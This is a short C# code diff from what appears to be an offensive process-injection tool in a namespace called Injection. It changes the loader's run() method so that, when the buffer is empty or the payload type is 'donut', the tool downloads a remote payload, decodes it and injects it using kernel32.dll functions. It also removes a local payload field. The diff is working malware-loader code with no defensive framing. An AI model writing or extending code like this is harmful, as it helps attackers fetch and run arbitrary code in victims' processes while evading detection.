@@ -31,7 +31,6 @@ namespace Injection
 
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
         public delegate bool GetExitCodeThreadDelegate(IntPtr hThread, out uint lpExitCode);
-        private byte[] payload;
         public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             Console.WriteLine("[*] Decrypting payload...");
@@ -42,10 +41,14 @@ namespace Injection
 
         public override void run()
         {
-            if (this.payload == null || this.payload.Length == 0)
+
+            if (this.payload == null || this.payload.Length == 0 || this.payloadType == "donut")
             {
-                Console.WriteLine("Error: Buffer is empty.");
-                return;
+                if (!DownloadPayload())
+                {
+                    return;
+                }
+                this.payload = GetDecodedPayload();
             }
 
             Console.WriteLine("[*] Starting injection using kernel32.dll functions...");
